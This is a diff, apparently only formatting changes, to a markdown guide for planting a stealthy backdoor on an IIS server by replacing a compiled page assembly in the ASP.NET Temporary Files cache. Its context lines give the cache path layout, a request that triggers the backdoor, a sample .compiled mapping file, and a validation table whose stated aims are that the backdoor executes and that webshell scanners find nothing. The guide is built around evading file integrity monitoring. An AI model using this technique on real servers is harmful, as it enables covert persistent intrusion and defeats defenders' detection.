@@ -27,6 +27,7 @@ No web root files touched. Most scanners/FIM ignore cache dir.
 ### Step 1 — Compilation Cache Layout
 
 For `http://target.example.com/index.aspx`:
+
 ```
 AppID:         /LM/W3SVC/1/ROOT
 Cache root:    C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files\root\
@@ -34,7 +35,7 @@ Cache dir:     <root>\<hash1>\<hash2>\
 ```
 
 | File | Role |
-|------|------|
+| ------ | ------ |
 | `*.compiled` | XML mapping virtual path → assembly + type |
 | `App_Web_*.dll` | Compiled page assembly |
 | `hash\hash.web` | IIS/web.config hash; changes trigger recompile |
@@ -116,6 +117,7 @@ for ($i = 0; $i -lt [int]::MaxValue; $i++) {
 ## Example Requests
 
 **Trigger backdoor:**
+
 ```
 GET /about.aspx HTTP/1.1
 Host: target.example.com
@@ -125,6 +127,7 @@ HTTP/1.1 200 OK
 ```
 
 **Cache path for Default Web Site:**
+
 ```
 Physical path:  C:\inetpub\wwwroot
 AppID:          /LM/W3SVC/1/ROOT
@@ -133,6 +136,7 @@ DLL:            App_Web_about.dll
 ```
 
 **`about.aspx.compiled`:**
+
 ```xml
 <?xml version="1.0" encoding="utf-8"?>
 <preserve resultType="3" virtualPath="/about.aspx" hash="0x..." filehash="0x..."
@@ -146,7 +150,7 @@ DLL:            App_Web_about.dll
 ## Validation
 
 | Test | Expected Result |
-|------|----------------|
+| ------ | ---------------- |
 | Request `/about.aspx` after DLL swap | Backdoor executes |
 | Check web root for new `.aspx` | None |
 | Run webshell scanner against web root | No detections |
